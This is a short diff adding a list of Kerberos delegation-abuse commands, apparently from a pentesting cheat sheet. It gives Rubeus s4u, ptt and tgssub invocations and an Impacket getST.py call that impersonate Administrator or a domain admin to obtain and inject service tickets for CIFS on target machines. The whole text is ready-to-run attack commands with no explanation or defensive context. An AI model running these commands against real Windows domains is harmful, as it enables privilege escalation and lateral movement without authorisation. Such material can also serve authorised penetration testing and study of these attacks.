@@ -1,0 +1,7 @@
+Rubeus.exe s4u /self /nowrap /impersonateuser:"Administrator" /altservice:"cifs/srv001.domain.local" /ticket:"base64ticket"
+Rubeus.exe ptt /ticket:"base64ticket"
+Rubeus.exe s4u /self /nowrap /impersonateuser:"Administrator" /altservice:"cifs/srv001" /ticket:"base64ticket" /ptt
+export KRB5CCNAME="/path/to/ticket.ccache"
+getST.py -self -impersonate "DomainAdmin" -altservice "cifs/machine.domain.local" -k -no-pass -dc-ip "DomainController" "domain.local"/'machine$'
+Rubeus.exe s4u /user:${computerAccount} /msdsspn:cifs/${computerDNS} /impersonateuser:${localAdmin} /ticket:${TGT} /nowrap
+Rubeus.exe tgssub /ticket:${ticket} /altservice:cifs/${ServerDNSName} /ptt
